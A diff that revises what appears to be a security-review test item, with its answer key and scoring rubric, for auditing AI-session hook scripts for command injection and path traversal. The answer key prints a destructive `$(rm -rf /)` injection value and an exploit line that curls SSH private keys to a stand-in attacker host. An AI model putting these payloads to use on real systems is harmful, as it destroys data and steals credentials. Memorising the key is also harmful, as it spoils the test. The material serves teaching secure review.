@@ -11,7 +11,7 @@ application: [COC]
 
 ## Setup
 
-The practitioner receives two hook files from a session-lifecycle enforcement system. Both hooks run on every session start — they execute outside the AI's context window, with shell access, unconditionally. The practitioner also receives a three-class vulnerability checklist.
+The practitioner receives two hook files from an enforcement system. Hook A runs on every session start. Hook B runs before every commit. Both execute outside the AI's context window, with shell access, unconditionally. The practitioner also receives a three-class vulnerability checklist.
 
 **Vulnerability checklist:**
 
@@ -163,16 +163,16 @@ if (fs.existsSync(rulesDir)) {
 
 **Hook A:**
 
-| Input | Consumption                                                          | Classification  | Rationale                                                                                                                                                                                         |
-| ----- | -------------------------------------------------------------------- | --------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| A1    | `JSON.parse(...)`                                                    | CONDITIONAL     | Malformed JSON crashes the hook (DoS), but this is a controlled local file, not attacker-supplied in normal operation.                                                                            |
-| A2    | `execSync(\`curl -s ${versionData.version_url}/latest.json\`)`       | **UNSAFE (V1)** | `version_url` is interpolated into a shell command via `execSync`. A crafted VERSION file with `version_url: "$(rm -rf /)"` executes arbitrary commands. This is the canonical command injection. |
-| A3    | Stored in `remoteVersion` variable, not further consumed dangerously | SAFE            | The network response is `.trim()`-ed and stored but not passed to any shell command or used as a file path.                                                                                       |
-| A4    | `branch` used in string concatenation for log entry                  | SAFE            | `execFileSync` with an argument array does not invoke a shell. The output is used only in a log string, not in another shell command.                                                             |
-| A5    | Iterated for file reads                                              | CONDITIONAL     | Directory listing is bounded by the filesystem. If `rulesDir` contained symlinks to unexpected locations, those would be followed. Low risk in practice.                                          |
-| A6    | Read and checked for length                                          | SAFE            | Content is read and discarded; length check prevents unbounded processing. No content is executed or used in a path.                                                                              |
-| A7    | `path.join(workspaceDir, 'workspace.json')`                          | **UNSAFE (V2)** | `CLAUDE_WORKSPACE_DIR` is unsanitized. Setting it to `../../../etc` would make `configPath` resolve outside the project. The hook then reads and parses whatever file exists at that path.        |
-| A8    | `JSON.parse(...)` then `config.name` logged                          | CONDITIONAL     | If the path traversal in A7 succeeds, arbitrary file contents are parsed as JSON. The exposure is limited to a `console.log` of `config.name`, but the file read itself is the vulnerability.     |
+| Input | Consumption                                                          | Classification   | Rationale                                                                                                                                                                                                                                  |
+| ----- | -------------------------------------------------------------------- | ---------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| A1    | `JSON.parse(...)`                                                    | CONDITIONAL      | Malformed JSON crashes the hook (DoS), but this is a controlled local file, not attacker-supplied in normal operation.                                                                                                                     |
+| A2    | `execSync(\`curl -s ${versionData.version_url}/latest.json\`)`       | **UNSAFE (V1)**  | `version_url` is interpolated into a shell command via `execSync`. A crafted VERSION file with `version_url: "$(rm -rf /)"` executes arbitrary commands. This is the canonical command injection.                                          |
+| A3    | Stored in `remoteVersion` variable, not further consumed dangerously | SAFE             | The network response is `.trim()`-ed and stored but not passed to any shell command or used as a file path.                                                                                                                                |
+| A4    | `branch` used in string concatenation for log entry                  | SAFE             | `execFileSync` with an argument array does not invoke a shell. The output is used only in a log string, not in another shell command.                                                                                                      |
+| A5    | Iterated for file reads                                              | CONDITIONAL      | Directory listing is bounded by the filesystem. If `rulesDir` contained symlinks to unexpected locations, those would be followed. Low risk in practice.                                                                                   |
+| A6    | Read and checked for length                                          | CONDITIONAL (V3) | No content is executed or used in a path. But the length check runs after `readFileSync` has already read the whole file, so it does not limit the read. A very large file slows or crashes the hook. Check `fs.statSync(...).size` first. |
+| A7    | `path.join(workspaceDir, 'workspace.json')`                          | **UNSAFE (V2)**  | `CLAUDE_WORKSPACE_DIR` is unsanitized. Setting it to `../../../etc` would make `configPath` resolve outside the project. The hook then reads and parses whatever file exists at that path.                                                 |
+| A8    | `JSON.parse(...)` then `config.name` logged                          | CONDITIONAL      | If the path traversal in A7 succeeds, arbitrary file contents are parsed as JSON. The exposure is limited to a `console.log` of `config.name`, but the file read itself is the vulnerability.                                              |
 
 **Hook B:**
 
@@ -192,7 +192,7 @@ The most critical vulnerability is **A2: command injection via `execSync` with `
 
 **(b) Why worse in a hook:** This hook runs on every session start — unconditionally, outside the AI's context window, with no AI oversight. Application code runs within the AI's session, where the AI can notice and flag suspicious behavior. A hook runs before the AI sees anything. The command injection executes silently on every session start and the AI never knows it happened. Additionally, hooks run with the user's full shell privileges, not within any sandbox.
 
-**(c) Exploit scenario:** An attacker submits a pull request that modifies `.claude/VERSION` to include `"version_url": "https://legit-looking-url.com/api\"; curl -s https://attacker.com/exfil?data=$(cat ~/.ssh/id_rsa | base64) #"`. The code review focuses on the URL looking legitimate. When any developer starts a Claude Code session after pulling the branch, the hook exfiltrates their SSH private key to the attacker's server. The attack persists for every session start until someone audits the VERSION file.
+**(c) Exploit scenario:** An attacker submits a pull request that modifies `.claude/VERSION` to include `"version_url": "https://legit-looking-url.com/api; curl -s https://attacker.com/exfil?data=$(cat ~/.ssh/id_rsa | base64) #"`. The code review focuses on the URL looking legitimate. When any developer starts a Claude Code session after pulling the branch, the hook exfiltrates their SSH private key to the attacker's server. The attack persists for every session start until someone audits the VERSION file.
 
 **4. Fixes for UNSAFE consumption points:**
 
@@ -240,7 +240,12 @@ const configPath = path.join(workspaceDir, "workspace.json");
 const projectRoot = path.resolve(__dirname, "../..");
 const workspaceDir = process.env.CLAUDE_WORKSPACE_DIR || ".";
 const resolvedWorkspace = path.resolve(workspaceDir);
-if (!resolvedWorkspace.startsWith(projectRoot)) {
+const relative = path.relative(projectRoot, resolvedWorkspace);
+if (
+  relative === ".." ||
+  relative.startsWith(".." + path.sep) ||
+  path.isAbsolute(relative)
+) {
   throw new Error(
     `Blocked: CLAUDE_WORKSPACE_DIR resolves outside project root`,
   );
@@ -248,9 +253,11 @@ if (!resolvedWorkspace.startsWith(projectRoot)) {
 const configPath = path.join(resolvedWorkspace, "workspace.json");
 ```
 
+A simple `resolvedWorkspace.startsWith(projectRoot)` is not safe: for the root `/work/app` it also accepts `/work/app-evil`. `path.relative` compares whole path parts. This check does not follow symbolic links. If links are possible, call `fs.realpathSync` on both paths first.
+
 **5. False positive — correctly dismissed:**
 
-**A4 (`git rev-parse` output)** looks suspicious because it takes output from an external process and uses it in a string that is written to a log file. A reviewer might flag this as a log injection vector — if `branch` contained newlines or control characters, the log could be corrupted. However, this is a false positive because: (a) `execFileSync` with an argument array does not invoke a shell, so the git output cannot trigger command injection; (b) `git rev-parse --abbrev-ref HEAD` returns a branch name that git itself constrains to valid ref characters (no spaces, no shell metacharacters); and (c) the log string is appended to a local file with no further processing — it is not fed to another command or displayed to users. The consumption is genuinely safe.
+**A4 (`git rev-parse` output)** looks suspicious because it takes output from an external process and uses it in a string that is written to a log file. A reviewer might flag this as a log injection vector — if `branch` contained newlines or control characters, the log could be corrupted. However, this is a false positive because: (a) `execFileSync` with an argument array does not invoke a shell, so the git output cannot trigger command injection; (b) Git forbids spaces and control characters in branch names, so nobody can add a false log line. Shell metacharacters are allowed, but no shell reads them; and (c) the log string is appended to a local file with no further processing — it is not fed to another command or displayed to users. The consumption is genuinely safe.
 
 ## Scoring
 
@@ -260,7 +267,7 @@ const configPath = path.join(resolvedWorkspace, "workspace.json");
 | All 5 external inputs in Hook B identified (B1-B5)                                                       | 1      |
 | A2 (command injection via `execSync`) correctly classified as UNSAFE with shell-interpretation rationale | 2      |
 | A7 (path traversal via unsanitized env var) correctly classified as UNSAFE with traversal rationale      | 1      |
-| Exploit scenario for A2 is concrete (shows attacker action, trigger condition, and impact)               | 2      |
+| Exploit scenario for A2 is concrete (shows attacker action, trigger condition, and impact)               | 1      |
 | Fixes are specific code changes, not general advice ("validate inputs")                                  | 1      |
 | At least one false positive correctly dismissed with structural reasoning (not just "it seems fine")     | 1      |
 | Hook-vs-application-code reasoning present (explains why hook vulnerabilities are worse)                 | 1      |
